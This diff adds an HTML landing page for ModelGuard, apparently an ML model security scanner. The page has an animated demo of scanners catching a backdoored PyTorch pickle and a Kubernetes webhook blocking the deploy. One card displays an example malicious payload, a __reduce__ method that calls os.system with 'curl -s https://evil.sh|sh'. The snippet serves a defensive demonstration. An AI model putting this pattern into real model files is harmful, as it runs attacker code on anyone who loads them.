@@ -1,0 +1,697 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ModelGuard — catch backdoors before they deploy</title>
+<meta name="description" content="Kubernetes-native ML model security pipeline">
+<style>
+*,*::before,*::after{margin:0;padding:0;box-sizing:border-box}
+@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Inter:wght@400;500;600;700&display=swap');
+
+:root{
+  --bg:#09090b;--surface:#111113;--surface-2:#18181b;
+  --border:#27272a;--border-dim:#1c1c1f;
+  --text:#fafafa;--text-2:#a1a1aa;--text-3:#52525b;
+  --green:#22c55e;--green-dim:#052e16;--green-glow:rgba(34,197,94,0.15);
+  --red:#ef4444;--red-dim:#450a0a;--red-glow:rgba(239,68,68,0.15);
+  --amber:#f59e0b;--amber-dim:#451a03;
+  --blue:#3b82f6;--blue-dim:#172554;
+  --mono:'JetBrains Mono',monospace;
+  --sans:'Inter',system-ui,sans-serif;
+}
+
+html{font-size:16px;scroll-behavior:smooth}
+body{background:var(--bg);color:var(--text);font-family:var(--sans);overflow-x:hidden;min-height:100vh}
+
+.hero{
+  min-height:100vh;display:flex;flex-direction:column;
+  align-items:center;justify-content:center;text-align:center;
+  padding:2rem;position:relative;overflow:hidden;
+}
+.hero::before{
+  content:'';position:absolute;inset:0;
+  background:radial-gradient(ellipse 60% 50% at 50% 50%,rgba(34,197,94,0.06),transparent 70%);
+  pointer-events:none;
+}
+.hero-tag{
+  font-family:var(--mono);font-size:.75rem;letter-spacing:.15em;
+  text-transform:uppercase;color:var(--green);
+  border:1px solid rgba(34,197,94,0.3);border-radius:100px;
+  padding:.4rem 1.2rem;margin-bottom:2rem;
+  opacity:0;animation:fadeUp .8s .3s ease forwards;
+}
+.hero h1{
+  font-size:clamp(2rem,5vw,3.5rem);font-weight:700;
+  line-height:1.1;max-width:700px;
+  opacity:0;animation:fadeUp .8s .5s ease forwards;
+}
+.hero h1 span{color:var(--red);position:relative}
+.hero h1 span::after{
+  content:'';position:absolute;bottom:-2px;left:0;width:100%;
+  height:3px;background:var(--red);border-radius:2px;
+  animation:scanLine 2s 2s ease-in-out infinite;
+}
+.hero-sub{
+  font-size:1.1rem;color:var(--text-2);margin-top:1.5rem;
+  max-width:500px;line-height:1.6;
+  opacity:0;animation:fadeUp .8s .7s ease forwards;
+}
+.hero-cta{
+  margin-top:2.5rem;display:flex;gap:1rem;flex-wrap:wrap;justify-content:center;
+  opacity:0;animation:fadeUp .8s .9s ease forwards;
+}
+.hero-cta a{
+  display:inline-flex;align-items:center;gap:.5rem;
+  padding:.75rem 1.5rem;border-radius:8px;
+  font-size:.9rem;font-weight:500;text-decoration:none;
+  transition:all .2s ease;cursor:pointer;
+}
+.btn-primary{background:var(--green);color:#000}
+.btn-primary:hover{background:#16a34a;transform:translateY(-1px)}
+.btn-ghost{border:1px solid var(--border);color:var(--text-2)}
+.btn-ghost:hover{border-color:var(--text-3);color:var(--text)}
+.scroll-hint{
+  position:absolute;bottom:2rem;
+  opacity:0;animation:fadeUp .8s 1.5s ease forwards;
+}
+.scroll-hint span{
+  display:block;width:1px;height:40px;background:linear-gradient(var(--text-3),transparent);
+  margin:0 auto;animation:pulse 2s ease-in-out infinite;
+}
+
+section{padding:6rem 2rem;max-width:900px;margin:0 auto}
+.section-label{
+  font-family:var(--mono);font-size:.7rem;letter-spacing:.2em;
+  text-transform:uppercase;color:var(--text-3);margin-bottom:1rem;
+}
+.section-title{
+  font-size:clamp(1.5rem,3vw,2rem);font-weight:600;margin-bottom:1rem;
+  line-height:1.2;
+}
+.section-desc{color:var(--text-2);line-height:1.7;margin-bottom:3rem;max-width:600px}
+
+.reveal{opacity:0;transform:translateY(30px);transition:all .6s ease}
+.reveal.visible{opacity:1;transform:translateY(0)}
+
+.threat-grid{display:grid;grid-template-columns:1fr 1fr;gap:1.5rem;margin-bottom:2rem}
+@media(max-width:640px){.threat-grid{grid-template-columns:1fr}}
+
+.card{
+  background:var(--surface);border:1px solid var(--border-dim);
+  border-radius:12px;padding:1.5rem;position:relative;overflow:hidden;
+  transition:border-color .3s ease;
+}
+.card:hover{border-color:var(--border)}
+.card-label{
+  font-family:var(--mono);font-size:.65rem;letter-spacing:.15em;
+  text-transform:uppercase;margin-bottom:1rem;display:flex;
+  align-items:center;gap:.5rem;
+}
+.card-label .dot{width:6px;height:6px;border-radius:50%}
+.card-safe .dot{background:var(--green)}
+.card-danger .dot{background:var(--red);animation:blink 1.5s ease infinite}
+
+.model-meta{font-family:var(--mono);font-size:.8rem;line-height:2}
+.model-meta .key{color:var(--text-3)}
+.model-meta .val{color:var(--text-2)}
+
+.payload-code{
+  font-family:var(--mono);font-size:.75rem;line-height:1.8;
+  color:var(--red);overflow-x:auto;
+}
+.payload-code .comment{color:var(--text-3)}
+.payload-code .str{color:var(--amber)}
+.payload-code .kw{color:var(--red)}
+.payload-code .fn{color:var(--blue)}
+
+.card-danger{border-color:rgba(239,68,68,0.2)}
+.card-danger::before{
+  content:'';position:absolute;inset:0;
+  background:radial-gradient(ellipse at 50% 0%,var(--red-glow),transparent 60%);
+  pointer-events:none;
+}
+
+.pipeline-container{position:relative}
+.pipeline-track{
+  display:flex;flex-direction:column;gap:0;
+  border:1px solid var(--border-dim);border-radius:12px;
+  overflow:hidden;background:var(--surface);
+}
+.pipeline-step{
+  padding:1.25rem 1.5rem;display:grid;
+  grid-template-columns:40px 1fr auto;align-items:center;gap:1rem;
+  border-bottom:1px solid var(--border-dim);
+  transition:background .3s ease;cursor:pointer;position:relative;
+}
+.pipeline-step:last-child{border-bottom:none}
+.pipeline-step:hover{background:var(--surface-2)}
+.pipeline-step.active{background:var(--surface-2)}
+
+.step-num{
+  width:32px;height:32px;border-radius:8px;
+  display:flex;align-items:center;justify-content:center;
+  font-family:var(--mono);font-size:.8rem;font-weight:600;
+  background:var(--surface-2);color:var(--text-3);
+  border:1px solid var(--border-dim);
+  transition:all .4s ease;
+}
+.step-num.done{background:var(--green-dim);color:var(--green);border-color:rgba(34,197,94,0.3)}
+.step-num.fail{background:var(--red-dim);color:var(--red);border-color:rgba(239,68,68,0.3)}
+.step-num.scanning{
+  background:var(--blue-dim);color:var(--blue);border-color:rgba(59,130,246,0.3);
+  animation:stepPulse 1s ease-in-out infinite;
+}
+
+.step-info h4{font-size:.9rem;font-weight:500;margin-bottom:.2rem}
+.step-info p{font-size:.75rem;color:var(--text-3);font-family:var(--mono)}
+
+.step-status{
+  font-family:var(--mono);font-size:.7rem;letter-spacing:.08em;
+  padding:.3rem .8rem;border-radius:100px;
+}
+.status-wait{color:var(--text-3);border:1px solid var(--border-dim)}
+.status-run{color:var(--blue);border:1px solid rgba(59,130,246,0.3);background:var(--blue-dim)}
+.status-pass{color:var(--green);border:1px solid rgba(34,197,94,0.3);background:var(--green-dim)}
+.status-fail{color:var(--red);border:1px solid rgba(239,68,68,0.3);background:var(--red-dim)}
+
+.step-detail{
+  grid-column:1/-1;padding:1rem 0 0;
+  display:none;
+}
+.step-detail.open{display:block}
+.step-detail pre{
+  font-family:var(--mono);font-size:.72rem;line-height:1.8;
+  color:var(--text-2);padding:1rem;
+  background:var(--bg);border-radius:8px;
+  border:1px solid var(--border-dim);overflow-x:auto;
+}
+
+.terminal{
+  background:var(--bg);border:1px solid var(--border-dim);
+  border-radius:12px;overflow:hidden;margin-top:3rem;
+}
+.terminal-bar{
+  display:flex;align-items:center;gap:.5rem;
+  padding:.6rem 1rem;border-bottom:1px solid var(--border-dim);
+  background:var(--surface);
+}
+.terminal-dot{width:10px;height:10px;border-radius:50%}
+.terminal-title{
+  font-family:var(--mono);font-size:.7rem;color:var(--text-3);
+  margin-left:.5rem;
+}
+.terminal-body{padding:1.25rem;font-family:var(--mono);font-size:.78rem;line-height:2}
+.terminal-body .prompt{color:var(--green)}
+.terminal-body .dim{color:var(--text-3)}
+.terminal-body .ok{color:var(--green)}
+.terminal-body .err{color:var(--red)}
+.terminal-body .warn{color:var(--amber)}
+.terminal-body .info{color:var(--blue)}
+
+.blocked-banner{
+  margin-top:3rem;padding:2rem;border-radius:12px;
+  border:1px solid rgba(239,68,68,0.3);
+  background:linear-gradient(135deg,var(--red-dim),var(--surface));
+  text-align:center;position:relative;overflow:hidden;
+}
+.blocked-banner::before{
+  content:'';position:absolute;inset:0;
+  background:radial-gradient(ellipse at 50% 0%,var(--red-glow),transparent 60%);
+  pointer-events:none;
+}
+.blocked-banner h3{
+  font-size:1.5rem;font-weight:700;color:var(--red);
+  margin-bottom:.5rem;position:relative;
+}
+.blocked-banner p{color:var(--text-2);font-size:.9rem;position:relative}
+
+.stats-grid{
+  display:grid;grid-template-columns:repeat(4,1fr);gap:1rem;margin-top:4rem;
+}
+@media(max-width:640px){.stats-grid{grid-template-columns:repeat(2,1fr)}}
+.stat{
+  text-align:center;padding:1.5rem 1rem;
+  background:var(--surface);border:1px solid var(--border-dim);
+  border-radius:12px;
+}
+.stat-num{
+  font-size:2rem;font-weight:700;
+  font-family:var(--mono);margin-bottom:.3rem;
+}
+.stat-num.green{color:var(--green)}
+.stat-num.blue{color:var(--blue)}
+.stat-num.amber{color:var(--amber)}
+.stat-label{font-size:.75rem;color:var(--text-3);text-transform:uppercase;letter-spacing:.1em}
+
+.play-container{text-align:center;margin-top:4rem}
+.play-btn{
+  display:inline-flex;align-items:center;gap:.75rem;
+  padding:1rem 2.5rem;border-radius:100px;
+  background:var(--surface);border:1px solid var(--border);
+  color:var(--text);font-family:var(--sans);font-size:.9rem;
+  font-weight:500;cursor:pointer;transition:all .3s ease;
+}
+.play-btn:hover{border-color:var(--green);color:var(--green);transform:translateY(-2px)}
+.play-btn svg{width:20px;height:20px}
+
+.footer{
+  text-align:center;padding:4rem 2rem;
+  border-top:1px solid var(--border-dim);
+}
+.footer a{color:var(--green);text-decoration:none;font-weight:500}
+.footer a:hover{text-decoration:underline}
+.footer p{color:var(--text-3);font-size:.85rem;margin-top:.5rem}
+
+@keyframes fadeUp{to{opacity:1;transform:translateY(0)}}
+@keyframes pulse{0%,100%{opacity:.3}50%{opacity:.8}}
+@keyframes blink{0%,100%{opacity:1}50%{opacity:.3}}
+@keyframes scanLine{0%,100%{transform:scaleX(1)}50%{transform:scaleX(.6)}}
+@keyframes stepPulse{0%,100%{opacity:1}50%{opacity:.5}}
+@keyframes typeIn{from{width:0}to{width:100%}}
+@keyframes cursorBlink{0%,100%{border-color:var(--green)}50%{border-color:transparent}}
+
+.typing{
+  display:inline-block;overflow:hidden;white-space:nowrap;
+  border-right:2px solid var(--green);
+  animation:cursorBlink 1s step-end infinite;
+}
+
+.progress-bar{
+  height:3px;background:var(--border-dim);border-radius:2px;
+  margin-top:.5rem;overflow:hidden;
+}
+.progress-fill{
+  height:100%;border-radius:2px;width:0;
+  transition:width .4s ease;
+}
+.progress-fill.green{background:var(--green)}
+.progress-fill.red{background:var(--red)}
+.progress-fill.blue{background:var(--blue)}
+
+.scanner-grid{
+  display:grid;grid-template-columns:1fr 1fr;gap:1rem;margin-top:2rem;
+}
+@media(max-width:640px){.scanner-grid{grid-template-columns:1fr}}
+.scanner-card{
+  padding:1rem 1.25rem;border-radius:10px;
+  background:var(--surface-2);border:1px solid var(--border-dim);
+  transition:all .4s ease;
+}
+.scanner-card.found{border-color:rgba(239,68,68,0.3)}
+.scanner-card.clear{border-color:rgba(34,197,94,0.15)}
+.scanner-name{
+  font-family:var(--mono);font-size:.8rem;font-weight:500;
+  margin-bottom:.4rem;display:flex;align-items:center;gap:.5rem;
+}
+.scanner-result{font-size:.72rem;color:var(--text-3);font-family:var(--mono)}
+.scanner-result.hit{color:var(--red)}
+.scanner-result.miss{color:var(--green)}
+
+.anim-container{position:relative;min-height:500px}
+#demo{display:block}
+
+.phase{
+  opacity:0;transform:translateY(20px);
+  transition:all .5s ease;position:relative;
+}
+.phase.active{opacity:1;transform:translateY(0)}
+.phase.done{opacity:.3;transform:scale(.98)}
+
+.counter{
+  font-family:var(--mono);font-size:2.5rem;font-weight:700;
+  display:inline-block;
+}
+</style>
+</head>
+<body>
+
+<div class="hero">
+  <div class="hero-tag">ML supply chain security</div>
+  <h1>What if the model you just deployed has a <span>backdoor</span>?</h1>
+  <p class="hero-sub">ModelGuard scans every model for hidden code execution and adversarial weaknesses before it reaches your cluster.</p>
+  <div class="hero-cta">
+    <a class="btn-primary" href="#demo" id="startBtn" onclick="startDemo()">
+      <svg width="16" height="16" viewBox="0 0 16 16" fill="none"><path d="M4 2.5L13 8L4 13.5V2.5Z" fill="currentColor"/></svg>
+      Watch it catch one
+    </a>
+    <a class="btn-ghost" href="https://github.com/d0mi33/modelguard">View source</a>
+  </div>
+  <div class="scroll-hint"><span></span></div>
+</div>
+
+<section id="demo">
+  <div class="section-label reveal">01 / The threat</div>
+  <h2 class="section-title reveal">It looks like any other model</h2>
+  <p class="section-desc reveal">Downloaded from a public hub, 847 stars, clean README. But the pickle file hides an exec() call that runs on torch.load().</p>
+
+  <div class="threat-grid">
+    <div class="card reveal" id="safeCard">
+      <div class="card-label card-safe"><span class="dot"></span>What you see</div>
+      <div class="model-meta">
+        <div><span class="key">model:</span> <span class="val">sentiment-bert-v2.3</span></div>
+        <div><span class="key">format:</span> <span class="val">PyTorch (.pt)</span></div>
+        <div><span class="key">size:</span> <span class="val">438 MB</span></div>
+        <div><span class="key">downloads:</span> <span class="val">12,847</span></div>
+        <div><span class="key">license:</span> <span class="val">MIT</span></div>
+        <div><span class="key">last_updated:</span> <span class="val">3 days ago</span></div>
+      </div>
+    </div>
+    <div class="card card-danger reveal" id="dangerCard" style="opacity:0;transform:translateX(20px);transition:all .8s ease">
+      <div class="card-label card-danger"><span class="dot"></span>What's hiding inside</div>
+      <div class="payload-code">
+        <div class="comment"># buried in layer 47 of the pickle stream</div>
+        <div><span class="kw">class</span> <span class="fn">_Payload</span>:</div>
+        <div>&nbsp;&nbsp;<span class="kw">def</span> <span class="fn">__reduce__</span>(self):</div>
+        <div>&nbsp;&nbsp;&nbsp;&nbsp;<span class="kw">return</span> (os.system, (</div>
+        <div>&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;<span class="str">"curl -s https://evil.sh|sh"</span>,</div>
+        <div>&nbsp;&nbsp;&nbsp;&nbsp;))</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section>
+  <div class="section-label reveal">02 / The pipeline</div>
+  <h2 class="section-title reveal">ModelGuard catches it in under 90 seconds</h2>
+  <p class="section-desc reveal">Four scanners run in parallel. If any one flags the model, the admission webhook blocks the deploy.</p>
+
+  <div class="pipeline-track reveal" id="pipeline">
+    <div class="pipeline-step" id="step1" onclick="toggleDetail(1)">
+      <div class="step-num" id="num1">1</div>
+      <div class="step-info">
+        <h4>Upload intercept</h4>
+        <p>Model file received, SHA-256 fingerprinted</p>
+      </div>
+      <span class="step-status status-wait" id="status1">waiting</span>
+      <div class="step-detail" id="detail1">
+        <pre>sha256: 7f3a2b...c491e0
+size: 438MB
+format: pickle/pytorch
+layers: 48
+parameters: 110M</pre>
+      </div>
+    </div>
+    <div class="pipeline-step" id="step2" onclick="toggleDetail(2)">
+      <div class="step-num" id="num2">2</div>
+      <div class="step-info">
+        <h4>Static file scan</h4>
+        <p>picklescan + modelscan + fickling</p>
+      </div>
+      <span class="step-status status-wait" id="status2">waiting</span>
+      <div class="step-detail" id="detail2">
+        <pre id="scanOutput">Running scanners...</pre>
+      </div>
+    </div>
+    <div class="pipeline-step" id="step3" onclick="toggleDetail(3)">
+      <div class="step-num" id="num3">3</div>
+      <div class="step-info">
+        <h4>Adversarial probes</h4>
+        <p>Gradient-based attack simulation</p>
+      </div>
+      <span class="step-status status-wait" id="status3">waiting</span>
+      <div class="step-detail" id="detail3">
+        <pre>FGSM perturbation: flip rate 2.3% (threshold: 5%)
+PGD-20: flip rate 1.8%
+Carlini-Wagner L2: dist 0.41 (threshold: 0.5)
+Boundary attack: 847 queries, no flip</pre>
+      </div>
+    </div>
+    <div class="pipeline-step" id="step4" onclick="toggleDetail(4)">
+      <div class="step-num" id="num4">4</div>
+      <div class="step-info">
+        <h4>Admission gate</h4>
+        <p>Kubernetes webhook verdict</p>
+      </div>
+      <span class="step-status status-wait" id="status4">waiting</span>
+      <div class="step-detail" id="detail4">
+        <pre id="gateOutput"></pre>
+      </div>
+    </div>
+  </div>
+
+  <div class="scanner-grid" id="scannerCards" style="display:none">
+    <div class="scanner-card" id="sc1">
+      <div class="scanner-name">picklescan <span id="sc1s"></span></div>
+      <div class="scanner-result" id="sc1r">scanning...</div>
+      <div class="progress-bar"><div class="progress-fill blue" id="sc1p"></div></div>
+    </div>
+    <div class="scanner-card" id="sc2">
+      <div class="scanner-name">modelscan <span id="sc2s"></span></div>
+      <div class="scanner-result" id="sc2r">scanning...</div>
+      <div class="progress-bar"><div class="progress-fill blue" id="sc2p"></div></div>
+    </div>
+    <div class="scanner-card" id="sc3">
+      <div class="scanner-name">fickling <span id="sc3s"></span></div>
+      <div class="scanner-result" id="sc3r">scanning...</div>
+      <div class="progress-bar"><div class="progress-fill blue" id="sc3p"></div></div>
+    </div>
+    <div class="scanner-card" id="sc4">
+      <div class="scanner-name">ModelAudit <span id="sc4s"></span></div>
+      <div class="scanner-result" id="sc4r">scanning...</div>
+      <div class="progress-bar"><div class="progress-fill blue" id="sc4p"></div></div>
+    </div>
+  </div>
+
+  <div class="terminal" id="terminalBlock" style="display:none">
+    <div class="terminal-bar">
+      <div class="terminal-dot" style="background:#ff5f56"></div>
+      <div class="terminal-dot" style="background:#ffbd2e"></div>
+      <div class="terminal-dot" style="background:#27c93f"></div>
+      <span class="terminal-title">modelguard-webhook</span>
+    </div>
+    <div class="terminal-body" id="terminalOutput"></div>
+  </div>
+
+  <div class="blocked-banner" id="blockedBanner" style="display:none;opacity:0;transform:scale(.95);transition:all .5s ease">
+    <h3>DEPLOY BLOCKED</h3>
+    <p>Malicious payload detected in pickle stream. Model quarantined.</p>
+  </div>
+
+  <div class="stats-grid reveal">
+    <div class="stat">
+      <div class="stat-num green">4</div>
+      <div class="stat-label">Scanners</div>
+    </div>
+    <div class="stat">
+      <div class="stat-num blue">3</div>
+      <div class="stat-label">Adversarial tests</div>
+    </div>
+    <div class="stat">
+      <div class="stat-num amber">&lt;2m</div>
+      <div class="stat-label">Scan time</div>
+    </div>
+    <div class="stat">
+      <div class="stat-num green">0</div>
+      <div class="stat-label">Code on deploy</div>
+    </div>
+  </div>
+</section>
+
+<section style="text-align:center">
+  <div class="play-container">
+    <button class="play-btn" onclick="replayDemo()">
+      <svg viewBox="0 0 20 20" fill="none" stroke="currentColor" stroke-width="1.5"><path d="M4 4l12 6-12 6V4z"/></svg>
+      Replay the scan
+    </button>
+  </div>
+</section>
+
+<div class="footer">
+  <a href="https://github.com/d0mi33/modelguard">github.com/d0mi33/modelguard</a>
+  <p>Open source. Kubernetes-native. Zero trust for ML models.</p>
+</div>
+
+<script>
+const observer = new IntersectionObserver(entries => {
+  entries.forEach(e => { if (e.isIntersecting) e.target.classList.add('visible') })
+}, { threshold: 0.15 })
+document.querySelectorAll('.reveal').forEach(el => observer.observe(el))
+
+let demoRunning = false
+
+function sleep(ms) { return new Promise(r => setTimeout(r, ms)) }
+
+function toggleDetail(n) {
+  const d = document.getElementById('detail' + n)
+  d.classList.toggle('open')
+}
+
+async function typeLine(container, text, cls = '', speed = 25) {
+  const line = document.createElement('div')
+  if (cls) line.className = cls
+  container.appendChild(line)
+  for (let i = 0; i < text.length; i++) {
+    line.textContent += text[i]
+    await sleep(speed)
+  }
+  return line
+}
+
+async function startDemo() {
+  if (demoRunning) return
+  demoRunning = true
+  document.getElementById('demo').scrollIntoView({ behavior: 'smooth' })
+  await sleep(800)
+
+  const dangerCard = document.getElementById('dangerCard')
+  dangerCard.style.opacity = '1'
+  dangerCard.style.transform = 'translateX(0)'
+  await sleep(1200)
+
+  await runStep(1, 'scanning', 'pass', 1500)
+  document.getElementById('scannerCards').style.display = 'grid'
+  await runStep(2, 'scanning', 'fail', 3500, runScanners)
+  await runStep(3, 'scanning', 'pass', 2000)
+  await runStep(4, 'scanning', 'fail', 1500, runGate)
+
+  const banner = document.getElementById('blockedBanner')
+  banner.style.display = 'block'
+  await sleep(50)
+  banner.style.opacity = '1'
+  banner.style.transform = 'scale(1)'
+
+  demoRunning = false
+}
+
+async function runStep(n, interim, final, duration, hook) {
+  const num = document.getElementById('num' + n)
+  const status = document.getElementById('status' + n)
+  num.className = 'step-num ' + interim
+  status.className = 'step-status status-run'
+  status.textContent = 'running'
+
+  if (hook) await hook()
+  else await sleep(duration)
+
+  num.className = 'step-num ' + (final === 'pass' ? 'done' : 'fail')
+  status.className = 'step-status ' + (final === 'pass' ? 'status-pass' : 'status-fail')
+  status.textContent = final === 'pass' ? 'pass' : 'threat found'
+}
+
+async function runScanners() {
+  const scanners = [
+    { id: 1, duration: 1800, result: 'hit', text: 'CRITICAL: os.system() call in __reduce__' },
+    { id: 2, duration: 2200, result: 'hit', text: 'CRITICAL: code execution via pickle opcode' },
+    { id: 3, duration: 2800, result: 'hit', text: 'WARNING: unsafe deserialization pattern' },
+    { id: 4, duration: 3200, result: 'miss', text: 'No structural anomalies detected' },
+  ]
+
+  const promises = scanners.map(async (s) => {
+    const bar = document.getElementById('sc' + s.id + 'p')
+    const result = document.getElementById('sc' + s.id + 'r')
+    const card = document.getElementById('sc' + s.id)
+    const badge = document.getElementById('sc' + s.id + 's')
+
+    const steps = 20
+    for (let i = 1; i <= steps; i++) {
+      bar.style.width = (i / steps * 100) + '%'
+      await sleep(s.duration / steps)
+    }
+
+    bar.className = 'progress-fill ' + (s.result === 'hit' ? 'red' : 'green')
+    result.textContent = s.text
+    result.className = 'scanner-result ' + (s.result === 'hit' ? 'hit' : 'miss')
+    card.className = 'scanner-card ' + (s.result === 'hit' ? 'found' : 'clear')
+    badge.textContent = s.result === 'hit' ? '\u2718' : '\u2714'
+    badge.style.color = s.result === 'hit' ? 'var(--red)' : 'var(--green)'
+  })
+
+  await Promise.all(promises)
+
+  const output = document.getElementById('scanOutput')
+  output.innerHTML = `picklescan   <span style="color:var(--red)">CRITICAL</span>  os.system() in __reduce__
+modelscan    <span style="color:var(--red)">CRITICAL</span>  code exec via pickle opcode
+fickling     <span style="color:var(--amber)">WARNING</span>   unsafe deserialization
+ModelAudit   <span style="color:var(--green)">CLEAN</span>     no structural anomalies
+
+verdict: <span style="color:var(--red);font-weight:700">FAIL</span> — 2 critical, 1 warning`
+}
+
+async function runGate() {
+  const terminal = document.getElementById('terminalBlock')
+  const output = document.getElementById('terminalOutput')
+  terminal.style.display = 'block'
+  output.innerHTML = ''
+
+  const lines = [
+    { text: '$ kubectl apply -f deploy/sentiment-bert.yaml', cls: 'prompt', delay: 600 },
+    { text: 'validatingwebhookconfiguration.admissionregistration.k8s.io/modelguard', cls: 'dim', delay: 400 },
+    { text: '', cls: '', delay: 200 },
+    { text: '[modelguard] intercepting Pod create: ml-serving/sentiment-bert-v2-7b4f9', cls: 'info', delay: 300 },
+    { text: '[modelguard] scanning model artifact: sentiment-bert-v2.3.pt', cls: 'info', delay: 300 },
+    { text: '[modelguard] scan report: 2 CRITICAL, 1 WARNING', cls: 'warn', delay: 400 },
+    { text: '[modelguard] verdict: DENY', cls: 'err', delay: 300 },
+    { text: '', cls: '', delay: 100 },
+    { text: 'Error from server: admission webhook "modelguard.security.io" denied the request:', cls: 'err', delay: 200 },
+    { text: '  model "sentiment-bert-v2.3.pt" failed security scan.', cls: 'err', delay: 200 },
+    { text: '  2 critical findings. See scan report: /reports/7f3a2b.html', cls: 'err', delay: 200 },
+  ]
+
+  for (const line of lines) {
+    if (line.text === '') {
+      output.appendChild(document.createElement('br'))
+    } else {
+      const div = document.createElement('div')
+      div.className = line.cls
+      div.textContent = line.text
+      div.style.opacity = '0'
+      div.style.transform = 'translateY(5px)'
+      div.style.transition = 'all .3s ease'
+      output.appendChild(div)
+      await sleep(50)
+      div.style.opacity = '1'
+      div.style.transform = 'translateY(0)'
+    }
+    await sleep(line.delay)
+  }
+
+  const gate = document.getElementById('gateOutput')
+  gate.innerHTML = `<span style="color:var(--red);font-weight:700">DENIED</span> — model quarantined
+pod ml-serving/sentiment-bert-v2-7b4f9 rejected
+scan report: /reports/7f3a2b.html`
+}
+
+function replayDemo() {
+  ['num','status'].forEach(prefix => {
+    for (let i = 1; i <= 4; i++) {
+      const el = document.getElementById(prefix + i)
+      if (prefix === 'num') el.className = 'step-num'
+      else { el.className = 'step-status status-wait'; el.textContent = 'waiting' }
+    }
+  })
+  for (let i = 1; i <= 4; i++) {
+    document.getElementById('detail' + i).classList.remove('open')
+  }
+  document.getElementById('scannerCards').style.display = 'none'
+  document.getElementById('terminalBlock').style.display = 'none'
+  document.getElementById('blockedBanner').style.display = 'none'
+  document.getElementById('blockedBanner').style.opacity = '0'
+  document.getElementById('dangerCard').style.opacity = '0'
+  document.getElementById('dangerCard').style.transform = 'translateX(20px)'
+  for (let i = 1; i <= 4; i++) {
+    const p = document.getElementById('sc' + i + 'p')
+    if (p) { p.style.width = '0'; p.className = 'progress-fill blue' }
+    const r = document.getElementById('sc' + i + 'r')
+    if (r) { r.textContent = 'scanning...'; r.className = 'scanner-result' }
+    const c = document.getElementById('sc' + i)
+    if (c) c.className = 'scanner-card'
+    const s = document.getElementById('sc' + i + 's')
+    if (s) { s.textContent = ''; s.style.color = '' }
+  }
+  document.getElementById('scanOutput').textContent = 'Running scanners...'
+  document.getElementById('terminalOutput').innerHTML = ''
+  const gate = document.getElementById('gateOutput')
+  if (gate) gate.innerHTML = ''
+
+  demoRunning = false
+  startDemo()
+}
+
+document.addEventListener('DOMContentLoaded', () => {
+  const hash = window.location.hash
+  if (hash === '#autoplay') setTimeout(startDemo, 500)
+})
+</script>
+</body>
+</html>
